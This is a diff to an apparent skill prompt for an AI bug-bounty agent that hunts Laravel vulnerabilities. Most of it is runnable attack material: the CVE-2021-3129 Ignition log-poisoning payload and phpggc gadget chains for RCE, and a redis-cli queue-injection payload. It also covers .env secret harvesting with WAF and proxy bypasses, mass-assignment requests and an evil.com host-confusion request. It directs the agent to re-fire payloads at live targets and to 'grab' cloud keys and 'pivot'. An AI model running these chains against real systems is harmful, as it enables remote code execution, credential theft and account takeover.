@@ -132,227 +132,322 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 ## Skill Methodology (Inlined)
 
-# HUNT-LARAVEL — Laravel Specific Vulnerabilities
-
 ## Crown Jewel Targets
 
-Laravel debug mode enabled in production = instant RCE via Ignition (CVE-2021-3129).
+Laravel is the dominant PHP MVC framework with strong security defaults (parameterized query builder, CSRF protection, bcrypt). The recurring class of "Laravel-specific vulnerabilities" that pays on real programs is **configuration drift, not novel 0-days**: debug mode left on, `.env` exposure, ungated debug dashboards, and APP_KEY abuse. Each of these is a low-effort, high-impact finding.
 
-**Highest-value findings:**
-- **Ignition RCE (CVE-2021-3129)** — `APP_DEBUG=true` + Laravel < 8.4.2 → `/_ignition/execute-solution` RCE without auth
-- **Telescope dashboard** — `/telescope` exposes full request/response logs, DB queries, Redis commands, scheduled jobs, environment variables
-- **Horizon dashboard** — `/horizon` exposes queue job details, failed jobs with full payloads (may contain API keys, PII)
-- **Signed URL manipulation** — if `URL::signedRoute` validates wrong params → bypass signed URL → unauthorized actions
-- **.env exposure** — `APP_KEY` leaked → decrypt all encrypted cookies → forge session → ATO
+**Highest-value chains:**
+- **Debug mode → Ignition RCE (CVE-2021-3129)** — `APP_DEBUG=true` in production turns `/_ignition/execute-solution` into unauthenticated RCE via log-poisoning → phar deserialization. The #1 finding on real Laravel programs (Critical 9.8, in CISA KEV).
+- **`.env` exposure** — one GET to `/.env` leaks `APP_KEY`, `DB_PASSWORD`, `AWS_*`, `MAIL_*`, `JWT_SECRET`. `APP_KEY` unlocks signed-cookie forgery (ATO) and, on ≤5.6.29, deserialization RCE (CVE-2018-15133). Mass-scanning campaigns (Palo Alto Unit 42, 110k domains) prove attacker interest (Critical).
+- **Unauthenticated Telescope / Horizon** — `/telescope/*` and `/horizon/*` left ungated leak request bodies, Bearer tokens, sessions, DB queries with real data, failed-job stack traces, and env (High–Critical).
+- **APP_KEY → cookie/session forgery** — forge encrypted session cookies to set `user`/`user_id` → ATO without password; on old versions full `unserialize()` RCE (CVE-2018-15133, High).
+- **Queue deserialization RCE** — attacker write access to the queue (Redis/SQS/DB) + `unserialize($data['command'])` before hash validation → RCE with **no APP_KEY required** (Critical).
+- **Mass assignment** — mis-scoped `$fillable`/`$guarded`, JSON-column nesting (`foo->bar`), and table-name stripping (CVE-2020-24940/24941) → `is_admin`/`role_id`/`email_verified_at` overwrite → priv-esc/ATO (High).
+
+**Asset types that pay most:**
+- Any Laravel app with `APP_DEBUG=true` (detect via Whoops stack trace or `_ignition/health-check`)
+- Production apps serving `/.env`, `/.env.bak`, `/.git` with `.env` in history
+- Apps with Telescope/Horizon installed as normal (non-dev) dependencies
+- POST/PATCH endpoints hitting Eloquent `create`/`update`/`fill` with `$request->all()`
+- Signed-URL routes (password reset, unsubscribe, email verify) and `URL::temporarySignedRoute()`
 
 ---
 
-## Phase 1 — Fingerprint Laravel
+## Attack Surface Signals
 
-```bash
-# Laravel-specific indicators
-curl -sI https://$TARGET/ | grep -i "laravel_session\|x-powered-by.*php"
-curl -s https://$TARGET/ | grep -i "laravel\|Illuminate\|csrf-token"
-
-# Common Laravel paths
-for path in /storage /public /resources "/vendor/laravel" "/.env" "/artisan"; do
-  STATUS=$(curl -s -o /dev/null -w "%{http_code}" "https://$TARGET$path")
-  [ "$STATUS" != "404" ] && echo "$path: $STATUS"
-done
-
-# Check error page (trigger 404)
-curl -s "https://$TARGET/definitely-does-not-exist-xyz" | grep -i "laravel\|Whoops\|Ignition\|symfony"
+```
+APP_DEBUG=true with Ignition/Whoops error renderer
+/_ignition/* endpoints (execute-solution, health-check, share-report)
+/.env and variants exposed (direct or via directory listing / .git)
+/telescope, /telescope/api/*, /horizon, /horizon/api/* debug dashboards
+laravel_session / XSRF-TOKEN cookies (framework fingerprint)
+/storage/logs/laravel.log exposed
+/.git/config readable -> harvest .env from history
+/logs or /log-viewer (rap2hpoutre laravel-log-viewer)
+/voyager, /nova, /pulse, /spark admin panels
+Queue endpoints (Redis laravel_database_queues:*, SQS, failed_jobs table)
+Blade views rendering user input with {!! !!}
+Signed-URL routes: /email/verify/{id}/{hash}, /unsub/{id}?signature=...
 ```
 
+**Error / fingerprint signals:**
+```
+Whoops\Exception\ErrorException
+Illuminate\... namespaces in stack trace
+vendor/laravel/framework/src/... paths
+"MethodNotAllowedHttpException" (405 on POST-to-GET-only route)
+"_ignition/execute-solution" 405 on GET = route exists
+XSRF-TOKEN meta tag in page source
+```
+
+**Behavioral signals:**
+- Any exception returns a full stack trace with `$_SERVER`/`$_ENV` (debug on)
+- `POST /` with no body → 405 MethodNotAllowedHttpException showing secrets
+- `GET /.env` returns `APP_KEY=base64:...`, `DB_PASSWORD=...` lines
+- `/_ignition/health-check` returns JSON with app version
+- 200 on `/telescope/requests` or `/horizon/api/stats` = exposed dashboard
+
 ---
 
-## Phase 2 — Debug Mode & Ignition RCE (CVE-2021-3129)
+## Step-by-Step Hunting Methodology
+
+### Phase 1 — Fingerprint Laravel
 
 ```bash
-# Step 1: Check if debug mode is enabled (Whoops error page)
-curl -s "https://$TARGET/nonexistent" | grep -i "Whoops\|APP_DEBUG\|Ignition"
+# Cookies and meta tag
+curl -sk -c - https://$TARGET/ | grep -iE "laravel_session|XSRF-TOKEN|csrf-token"
+# _ignition health-check (200 JSON = Ignition present)
+curl -sk -o /dev/null -w "%{http_code}\n" https://$TARGET/_ignition/health-check
+# Trigger error: POST to a GET-only route (405 + stack trace if debug on)
+curl -sk -X POST https://$TARGET/ -d '' | grep -iE "Whoops|Illuminate|APP_KEY|DB_"
+```
 
-# If Whoops/Ignition is visible → debug mode ON → test CVE-2021-3129
+### Phase 2 — Debug mode & Ignition RCE (CVE-2021-3129) — HIGHEST VALUE
 
-# Step 2: Check Ignition endpoint
-curl -s "https://$TARGET/_ignition/health-check" | head -5
+Conditions: `APP_DEBUG=true`, `facade/ignition` < 2.5.2 (Laravel < 8.4.2). Unauthenticated.
 
-# Step 3: CVE-2021-3129 — Laravel < 8.4.2 RCE via log file manipulation
-# (Requires debug mode + writable storage/logs)
-# Tool: ambionics/laravel-ignition-rce
-git clone https://github.com/ambionics/laravel-ignition-rce /tmp/laravel-rce
-php /tmp/laravel-rce/exploit.php https://$TARGET "id"
+```bash
+# 1) Confirm the sink exists (GET returns 405)
+curl -sk -o /dev/null -w "%{http_code}\n" "https://$TARGET/_ignition/execute-solution"
 
-# Manual test — send solution request
-curl -s -X POST "https://$TARGET/_ignition/execute-solution" \
+# 2) Poison the log (Ambionics/Lexfo chain)
+curl -sk -X POST "https://$TARGET/_ignition/execute-solution" \
   -H "Content-Type: application/json" \
   -d '{
     "solution": "Facade\\Ignition\\Solutions\\MakeViewVariableOptionalSolution",
     "parameters": {
-      "variableName": "x",
-      "viewFile": "php://filter/write=convert.base64-decode/resource=../storage/logs/laravel.log"
+      "variableName": "cve20213129",
+      "viewFile": "php://filter/write=convert.iconv.utf-8.utf-16le|convert.quoted-printable-encode|convert.iconv.utf-16le.utf-8|convert.base64-decode/resource=../storage/logs/laravel.log"
     }
   }'
+# 3) Convert to PHAR + trigger phar:// deserialization (phpggc monolog/rce1).
+#    Full chain: python3 laravel-exploit.py https://$TARGET/ --clear-logs --shell "id"
 ```
 
----
+Automated: `nuclei -t http/cves/2021/CVE-2021-3129.yaml`, Metasploit `exploit/multi/php/ignition_laravel_debug_rce`.
 
-## Phase 3 — Laravel Telescope & Horizon
+### Phase 3 — `.env` and config exposure
 
 ```bash
-# Telescope — request/response logs, DB queries, jobs, cache, events
-curl -s "https://$TARGET/telescope" | grep -i "telescope\|laravel"
-curl -s "https://$TARGET/telescope/api/requests" | python3 -m json.tool 2>/dev/null | head -50
-curl -s "https://$TARGET/telescope/api/commands" | python3 -m json.tool 2>/dev/null | head -30
-curl -s "https://$TARGET/telescope/api/redis" | python3 -m json.tool 2>/dev/null | head -30
-curl -s "https://$TARGET/telescope/api/environment" | python3 -m json.tool 2>/dev/null | head -50
-
-# Horizon — queue worker dashboard
-curl -s "https://$TARGET/horizon" | grep -i "horizon\|laravel"
-curl -s "https://$TARGET/horizon/api/stats" | python3 -m json.tool 2>/dev/null
-curl -s "https://$TARGET/horizon/api/jobs/failed" | python3 -m json.tool 2>/dev/null | head -50
-# Failed job payloads often contain full request data including auth tokens
-
-# Common paths
-for path in /telescope /telescope/requests /telescope/api /horizon /horizon/api/stats; do
-  STATUS=$(curl -s -o /dev/null -w "%{http_code}" "https://$TARGET$path")
-  [ "$STATUS" = "200" ] && echo "[+] ACCESSIBLE: $TARGET$path"
+for p in .env .env.bak .env.old .env.backup .env.production .env.local .env.stage .env.dev .env.example .env_sample .env.save; do
+  curl -sk -o /dev/null -w "%{http_code} %{size_download} /$p\n" "https://$TARGET/$p"
 done
+curl -sk "https://$TARGET/.env"
+# Nginx hidden-file bypasses
+curl -sk "https://$TARGET/.env" -H "X-Original-URL: /.env"
+curl -sk "https://$TARGET/%2e%2e/.env"
+curl -sk "https://$TARGET///.env"
+# .git disclosure -> harvest .env from history
+curl -sk "https://$TARGET/.git/config"
+```
+
+### Phase 4 — Telescope / Horizon unauthorized access
+
+```bash
+curl -sk -o /dev/null -w "%{http_code}\n" "https://$TARGET/telescope/requests"
+curl -sk "https://$TARGET/telescope/api/requests?limit=50"   # request bodies + headers
+curl -sk "https://$TARGET/telescope/queries"                  # DB queries + bindings (real data)
+curl -sk "https://$TARGET/telescope/exceptions"
+curl -sk -o /dev/null -w "%{http_code}\n" "https://$TARGET/horizon/dashboard"
+curl -sk "https://$TARGET/horizon/api/stats"
+curl -sk "https://$TARGET/horizon/api/jobs/failed?starting_at=0"   # PII/tokens in failed jobs
+```
+
+### Phase 5 — APP_KEY abuse → cookie forgery / deserialization RCE
+
+`APP_KEY` = AES-256-CBC key (base64). Cookie format: `{"iv":"...","value":"...","mac":"..."}` base64, MAC = HMAC-SHA256(key, iv+value).
+
+```bash
+# CVE-2018-15133 (Laravel <=5.5.40 / 5.6.x <=5.6.29) via X-XSRF-TOKEN:
+phpggc -p -b "Laravel/RCE3" 'system("id")' > /tmp/payload.ser
+curl -sk -X POST "https://$TARGET/index.php" -H "X-XSRF-TOKEN: <encrypted_payload>" -H "Content-Type: application/json" -d '{}'
+# Modern abuse: forge encrypted session cookie setting user/user_id -> ATO; sign temporarySignedRoute links.
+```
+
+Metasploit: `exploit/unix/http/laravel_token_unserialize_exec` (auto-leaks APP_KEY).
+
+### Phase 6 — Queue deserialization RCE (no APP_KEY required)
+
+`CallQueuedHandler::getCommand()` calls `unserialize($data['command'])` **before** hash validation when `command` starts with `O:`. With queue write access (Redis/SQS/DB via leaked creds):
+
+```bash
+redis-cli -h $REDIS -a $PASS lpush "laravel_database_queues:default" \
+  '{"uuid":"x","displayName":"x","job":"Illuminate\\Queue\\CallQueuedHandler@call","maxTries":null,"maxExceptions":null,"failOnTimeout":false,"backoff":null,"timeout":null,"retryUntil":null,"data":{"commandName":"x","command":"O:41:\"Illuminate\\Foundation\\Bus\\PendingDispatch\":2:{...phpggc Laravel/RCE9 (PendingBroadcast)...}"}}'
+# Worker picks it up -> __destruct() executes (must be __destruct-based chain)
+```
+
+### Phase 7 — Mass assignment & signed URLs
+
+```bash
+# Mass assignment (CVE-2020-24941 JSON nesting, CVE-2020-24940 table-strip)
+curl -sk -X POST "https://$TARGET/api/users" -H "Content-Type: application/json" \
+  -d '{"name":"x","email":"a@e.com","password":"x","is_admin":true,"role_id":1,"email_verified_at":"2020-01-01"}'
+curl -sk -X PATCH "https://$TARGET/api/profile" -H "Content-Type: application/json" \
+  -d '{"options->is_premium": true}'
+
+# Signed URL: extract a signature, test replay/host confusion
+curl -sk -H "X-Forwarded-Host: evil.com" "https://$TARGET/unsub/123?signature=<sig>"
+```
+
+### Phase 8 — Ecosystem packages
+
+```bash
+# rap2hpoutre laravel-log-viewer arbitrary file read (CVE-2018-8947)
+curl -sk "https://$TARGET/logs/dl/<base64-prefixed-relative-path>"   # base64 of ../config/app.php
+# Voyager Compass file read (CVE-2019-17050), Laravel-Administrator upload (CVE-2020-10963)
 ```
 
 ---
 
-## Phase 3b — PHPUnit RCE (CVE-2017-9841)
+## Payload & Detection Patterns
 
-Laravel 4.8.28 ~ 5.x often ships `vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php` in production:
-```bash
-curl -d "<?php echo php_uname(); ?>" https://$TARGET/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
+**Ignition RCE poisoning payload (CVE-2021-3129):**
+```json
+{"solution":"Facade\\Ignition\\Solutions\\MakeViewVariableOptionalSolution","parameters":{"variableName":"x","viewFile":"php://filter/write=convert.iconv.utf-8.utf-16le|convert.quoted-printable-encode|convert.iconv.utf-16le.utf-8|convert.base64-decode/resource=../storage/logs/laravel.log"}}
 ```
 
-## Phase 3c — Exposed Storage Logs & Debug Mode
-
-Check for exposed Laravel logs and debug endpoints:
-```bash
-# Direct log access
-curl -s "https://$TARGET/storage/logs/laravel.log" | tail -50
-
-# Debug mode — trigger POST to a GET-only route
-curl -X POST "https://$TARGET/any-page" -v
-# If debug mode is on, full stack trace with env vars is shown
-
-# Parameter array trigger
-curl "https://$TARGET/param[]=0"
-# Laravel debug mode shows QueryException with DB credentials
+**CVE-2018-15133 manual gadget (PendingBroadcast → Dispatcher → system):**
+```php
+O:40:"Illuminate\Broadcasting\PendingBroadcast":2:{s:9:"\0*\0events";O:28:"Illuminate\Events\Dispatcher":1:{s:12:"\0*\0listeners";a:1:{s:N:"<cmd>";a:1:{i:0;s:6:"system";}}}s:8:"\0*\0event";s:N:"<cmd>";}
 ```
 
-## Phase 4 — .env File & APP_KEY Exposure
-
-```bash
-# Direct .env access
-curl -s "https://$TARGET/.env" | grep -i "APP_KEY\|DB_PASSWORD\|SECRET\|KEY"
-curl -s "https://$TARGET/.env.production"
-curl -s "https://$TARGET/.env.backup"
-curl -s "https://$TARGET/.env.local"
-
-# If APP_KEY found:
-APP_KEY="base64:XXXXXXX"
-echo "APP_KEY=$APP_KEY"
-# → Can decrypt all Laravel encrypted cookies
-# → Can forge session cookies → ATO for any user
-
-# Also check
-curl -s "https://$TARGET/storage/logs/laravel.log" | tail -100 | grep -i "exception\|error\|key\|password"
+**Queue `command` payload (Laravel/RCE9 PendingDispatch family, __destruct):**
 ```
+O:41:"Illuminate\Foundation\Bus\PendingDispatch":2:{...phpggc output...}
+```
+
+**Detection responses:**
+```
+# Confirmed debug-on:
+any 404/405/exception returns Whoops stack with $_SERVER/$_ENV (APP_KEY, DB creds).
+
+# Confirmed Ignition RCE:
+CVE-2021-3129 chain returns command output (id/whoami) or creates a file/state-change.
+
+# Confirmed .env exposure:
+response body contains APP_KEY=base64:... / DB_PASSWORD= / AWS_SECRET_ACCESS_KEY= lines.
+
+# Confirmed dashboard exposure:
+/telescope or /horizon returns 200 with JSON (request bodies, DB queries) or dashboard HTML.
+
+# Confirmed cookie forgery:
+forged session cookie is accepted -> authenticated as target user (state change proves it).
+```
+
+**Oracle rules:** 1) collect the baseline normal response first; 2) for RCE the oracle is executed-command output or a state-changing server action; for disclosure it is attacker-visible secret lines captured verbatim; 3) two consecutive reproducible results = confirmed.
 
 ---
 
-## Phase 5 — Signed URL Manipulation
+## Common Root Causes
 
-```bash
-# Laravel signed URLs contain signature param: ?signature=HASH
-# Find signed URL endpoints
-cat $RECON_BASE/$TARGET/urls.txt | grep "signature="
-
-# Test: modify a non-signature parameter — should fail validation
-SIGNED_URL="https://$TARGET/unsubscribe?user=123&email=test@test.com&signature=VALID_SIG"
-
-# Modify user ID → should fail if properly signed
-curl -s "${SIGNED_URL/user=123/user=999}"
-
-# Test signature bypass: remove signature entirely
-curl -s "${SIGNED_URL/&signature=VALID_SIG/}"
-
-# Test: does the app validate ALL parameters or just some?
-curl -s "${SIGNED_URL}&extra=malicious"
-```
+1. **`APP_DEBUG=true` in production** — Ignition becomes an unauthenticated RCE primitive; Whoops dumps `$_SERVER`/`$_ENV` including APP_KEY, DB/SMTP/cloud creds.
+2. **`.env` served from docroot** — nginx/php-fpm serving hidden files, directory listing, or `.git` with `.env` in history exposes the full secret set.
+3. **Ungated Telescope/Horizon** — installed as normal dependencies and left without the `Gate`/auth middleware; leak requests, tokens, queries, jobs, env.
+4. **APP_KEY leak / reuse** — reused keys across envs, weak keys; enables cookie/session forgery and (on old versions) deserialization RCE.
+5. **`unserialize()` of queue `command` before hash validation** — any attacker with queue write access achieves RCE without the key.
+6. **Mass assignment via mis-scoped `$fillable`/`$guarded`** — JSON-column nesting (`foo->bar`) and table-name stripping bypass the guard.
+7. **TrustProxies trusting `X-Forwarded-Host`** — signed-URL host confusion re-points reset links to attacker hosts (fixed by `TrustHosts`).
+8. **Third-party packages unpatched** — laravel-log-viewer file read, Voyager Compass, Laravel-Administrator upload, Backpack XSS.
 
 ---
 
-## Phase 6 — Mass Assignment via Eloquent
+## Bypass Techniques
 
-```bash
-# Laravel Eloquent ORM — if model uses $guarded=[] or $fillable=[] improperly
-# Test: add extra fields to update/create requests
-
-# Profile update
-curl -s -X POST "https://$TARGET/api/profile" \
-  -H "Cookie: laravel_session=SESSION" \
-  -H "Content-Type: application/json" \
-  -d '{"name": "Test", "email": "test@test.com", "is_admin": true, "role": "admin"}'
-
-# Registration
-curl -s -X POST "https://$TARGET/api/register" \
-  -H "Content-Type: application/json" \
-  -d '{"name": "Test", "email": "test@new.com", "password": "test123", "verified": true, "admin": 1}'
-```
+- **Nginx hidden-file / path bypass for `.env`** — `X-Original-URL`, `X-Rewrite-URL`, `%2e%2e/`, `///`, trailing-slash, `..;` variants when the proxy blocks `/.env` directly.
+- **`_ignition/execute-solution` vs WAF** — POST to the 405-confirmed route; vary JSON keys, add `X-HTTP-Method-Override`, split the `viewFile` filter chain, use URL-encoded JSON if a signature rule matches `php://filter`.
+- **Older-version CVE re-targeting** — fingerprint exact Ignition/framework version from `_ignition/health-check` or stack traces, then match to CVE-2021-3129 vs CVE-2020-13909/43996.
+- **Cookie forgery on modern Laravel** — even without deserialization, forge `laravel_session`/`XSRF-TOKEN` to impersonate users or bypass signed-URL expiry when APP_KEY is known.
+- **Queue RCE without credentials** — if Horizon write actions or a job-injection vector exist, drop a `command` starting with `O:`; __destruct chains fire in the queue handler even when __toString chains don't.
+- **Mass-assignment guard bypass** — JSON nesting (`options->is_premium`), table-name stripping (`{"users":{"is_admin":1}}`), and alternate key spelling (`role_id` vs `role`).
 
 ---
 
-## Phase 7 — Laravel Cookie Deserialization
+## Gate 0 Validation
 
-```bash
-# If APP_KEY is known, forge a session cookie with malicious serialized payload
-# Uses phpggc gadget chains
+Before reporting, you must demonstrate ONE of these with a full request→response pair, reproduced more than once:
 
-# Get the app key
-APP_KEY=$(curl -s "https://$TARGET/.env" | grep "^APP_KEY=" | cut -d= -f2)
+1. **Actual code execution (RCE)** — `id`/`whoami` output in the response or a distinct verifiable state change via CVE-2021-3129, CVE-2018-15133, or queue deserialization — not merely a debug stack trace.
+2. **Secret disclosure captured verbatim** — `APP_KEY=base64:...`, `DB_PASSWORD=...`, `AWS_*` from `/.env` or debug pages; capture the raw lines as evidence.
+3. **Authenticated-impersonation / ATO proven** — a forged encrypted cookie or session is accepted and reaches an authenticated-only resource/state change.
+4. **Dashboard data leakage proven** — Telescope/Horizon return request bodies, Bearer tokens, session IDs, or DB query bindings verbatim that an unauthenticated client must not see.
 
-# Generate payload with phpggc
-php phpggc Laravel/RCE5 system 'id' | base64
+**NOT EXPLOITED (at most POTENTIAL):**
+- A generic Whoops error page with no extractable secrets
+- "Version string suggests the CVE" without a live sink firing
+- A `.env` you can prove exists only by timing/404-vs-200 (no content read)
+- Telescope/Horizon 200 but only empty or public data
 
-# Sign the cookie with the app key using laravel-cookie-forge script
-# python3 laravel_cookie_forge.py --key "$APP_KEY" --payload "PHPGGC_PAYLOAD"
-```
-
----
-
-## Chain Table
-
-| Laravel finding | Chain to | Impact |
-|----------------|----------|--------|
-| Debug mode ON | CVE-2021-3129 Ignition RCE | Critical RCE |
-| Telescope accessible | Read API keys, DB queries, env vars | High - credential theft |
-| Horizon accessible | Read failed job payloads | High - PII/token exfil |
-| .env exposed with APP_KEY | Forge session cookie → ATO | Critical ATO |
-| Signed URL bypass | Unauthorized actions (unsubscribe any user, etc.) | Medium-High |
-| Mass assignment | Set is_admin=true → privilege escalation | Critical |
+Severity guide: unauthenticated RCE (Critical 9.8); `.env`/debug secret disclosure (High 7.5, or Critical when APP_KEY → ATO); unauthenticated Telescope/Horizon with request/token data (High); mass assignment to admin role (High); signed-URL host confusion (Medium 6.1).
 
 ---
 
-## Validation
+## Real Impact Examples
 
-- ✅ Ignition RCE: `id` command output returned in response
-- ✅ Telescope: API responses contain DB queries with credentials or user tokens
-- ✅ APP_KEY: Forged session cookie accepted, returns another user's profile
-- ✅ Mass assignment: `is_admin: true` accepted, account now has admin privileges
+**Scenario A — `.env` disclosure on Glovo (H1 #1580567).** An exposed Laravel `.env` leaked valid AWS, MySQL, Sendgrid, and other secrets; rated **Critical CVSS 10.0**. Lesson: one exposed `.env` on a real program is a top-severity finding — grab APP_KEY, cloud keys, and mailer creds, then pivot.
 
-**Severity:**
-- Ignition RCE: Critical
-- Telescope/Horizon with sensitive data: High
-- .env with APP_KEY: Critical
-- Mass assignment to admin: Critical
-- CVSS 3.1: Critical (9.8 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H) — Ignition RCE / APP_KEY decryption
-- CVSS 3.1: High (7.5 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N) — Telescope/Horizon data exposure
+**Scenario B — Debug mode + CVE-2021-3129 on MTN (H1 #2765259).** An `APP_DEBUG=true` Laravel instance (`mpos.mtn.co.sz`) was exploited with the full `_ignition/execute-solution` log-poisoning payload; rated Medium but the underlying primitive is unauthenticated RCE. Lesson: any debug-on Laravel instance is worth the full Ignition chain, not just the stack-trace leak.
+
+**Scenario C — Exposed logs/config on Starbucks (H1 #401098).** Laravel app logs + environment variables containing DB management credentials were publicly readable; rated High. Lesson: check `/storage/logs/laravel.log` and log-viewer routes — they are the `.env` equivalent when the config file itself is protected.
+
+**Scenario D — Actuator-style secret farm via Telescope (scanner-documented class).** Tenable WAS plugins 114404/114405 flag unauthenticated Horizon/Telescope ("unrestricted access"). A live Telescope `api/requests` returns every in-flight Authorization header. Lesson: dashboard exposure is a data-theft finding, not a cosmetic one.
+
+**Scenario E — Mass assignment to privilege escalation (CVE-2020-24940/24941 family).** `is_admin`/`role_id`/`email_verified_at` overwrite via mis-scoped guards is a standing reportable class; JSON-column nesting is the bypass that survives most `$guarded` audits.
+
+---
+
+## Disclosed Report Citations
+
+Distilled from 5 verified public HackerOne Laravel disclosures and 15 verified CVEs (confirmed against HackerOne report text, NVD, vendor advisory, or the ajaysenr disclosed-reports archive). Coverage: **5 cited-by-ID + 15 CVEs + 0 fabricated**. Excluded as unverifiable/out-of-class: CVE-2019-9081 (NVD Rejected), CVE-2018-15132 (PHP core, not Laravel), CVE-2021-21979 (Bitnami container, unconfirmed this pass), CVE-2020-15247 (October CMS, NVD lookup failed), and any specific H1 ID for Telescope/Horizon exposure (only scanner-documented).
+
+**HackerOne reports:**
+- **#1580567** — Glovo: exposed Laravel `.env` → valid AWS/MySQL/Sendgrid secrets — **Critical CVSS 10.0**.
+- **#1049402** — MTN Group: PHP info page exposing Laravel APP_KEY + SMTP/DB creds — High.
+- **#2765259** — MTN Group: debug mode enabled; CVE-2021-3129 exploited — Medium/CVSS 5.3.
+- **#401098** — Starbucks: Laravel app log & config disclosure (DB management creds) — High.
+- **#2784712** — AWS VDP: `.env` reachable via directory listing — High, marked Informative (customer-side).
+
+**CVEs:**
+- **CVE-2017-16894** — Laravel ≤5.5.21 `.env` disclosure (file_put_contents perms) — High 7.5.
+- **CVE-2017-9303** — Laravel 5.4.x password-reset host confusion — Medium 6.1.
+- **CVE-2018-15133** — Laravel ≤5.5.40/5.6.29 deserialization RCE via `X-XSRF-TOKEN` (APP_KEY) — High 8.1, **in CISA KEV**.
+- **CVE-2020-24940** — Laravel <6.18.34/7.23.2 Eloquent table-name stripping mass assignment — High 7.5.
+- **CVE-2020-24941** — Laravel <6.18.35/7.24.0 `$guarded` JSON-nesting bypass — High 7.5.
+- **CVE-2021-3129** — facade/ignition <2.5.2 unauthenticated RCE via `_ignition/execute-solution` — **Critical 9.8, in CISA KEV, exploited in the wild**.
+- **CVE-2021-43617** — Laravel ≤8.70.2 `.phar` upload bypass — Medium 5.3.
+- **CVE-2021-43996** — ignition <1.16.15/2.0.6 incorrect access control on "fix variable names" — Critical 9.8.
+- **CVE-2018-8947** — rap2hpoutre/laravel-log-viewer <0.13.0 arbitrary file read — High 7.5.
+- **CVE-2019-17050** — tcg/voyager ≤1.2.7 Compass arbitrary file read — High 7.2.
+- **CVE-2020-10963** — Laravel-Administrator ≤5.0.12 unrestricted `.php`-in-GIF upload RCE — High 7.2.
+
+**Excluded (unverifiable / not in class):**
+- **CVE-2019-9081** — NVD **Rejected**; frequently cited as Laravel debug-mode RCE; must NOT be used.
+- **CVE-2018-15132** — PHP core bug, not Laravel (adjacent numbering to 15133).
+- **CVE-2021-21979** — Bitnami container CVE, NVD lookup failed this pass.
+- **CVE-2020-15247** (October CMS) — NVD lookup failed this session; kept only as contextual reference.
+- Any H1 ID for Telescope/Horizon exposure — not found in the disclosed archive; documented only by scanner vendors.
+
+---
+
+## Validation Subagent
+
+Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
+
+1. Pass all evidence (endpoint, payload, gadget chain, request→response pairs) to the subagent.
+2. The subagent must independently **re-submit the payload to the live target** and confirm code execution (command output), forged-cookie acceptance with a state change, or verbatim secret lines — not restate the hypothesis.
+3. For disclosure findings, the subagent must re-fetch `/.env`, the debug error page, or the dashboard and confirm the sensitive artifacts appear verbatim.
+4. Only after validation succeeds, capture evidence, assign severity, and log the finding.
+
+This gate prevents "version string suggests the CVE", "debug page exists but leaks nothing", and "decoded the cookie locally" false positives from entering the report.
+
+## Related Skills & Chains
+
+- **`hunt-deserialization`** — PHP `unserialize()` gadgets (phpggc Laravel/Monolog chains) are shared technique; queue-`command` and encrypted-cookie sinks are Laravel-specific variants.
+- **`hunt-rce`** — Log-poisoning-to-phar and APP_KEY-token deserialization are RCE chains; cross-reference when CVE-2021-3129/15133 primitives are confirmed.
+- **`hunt-source-leak`** — `.env`, `/.git`, `storage/logs/laravel.log`, and leaked `composer.lock` are the classic discovery path for APP_KEY and version data.
+- **`hunt-authorization`** — Mass assignment (`is_admin`, `role_id`, JSON-nesting bypass) is the Eloquent variant of the broken-access-control family.
+- **`hunt-forgot-password` / `hunt-ato`** — Signed-URL host confusion and forged-session-cookie ATO chain directly into account takeover.
+- **`security-arsenal`** — `phpggc`, `laravel-exploit.py`, Metasploit modules (`laravel_token_unserialize_exec`, `ignition_laravel_debug_rce`), `composer audit`.
+- **`wstg`** — WSTG-CONF-05 (debug info), WSTG-CONF-04/05 (env/config exposure), WSTG-INPV-13 (code injection/deserialization), WSTG-ERRH-01 (stack-trace disclosure) are the governing tests; use `validate_poc()` and `log_finding()` per the standard workflow.
 
 ---
 
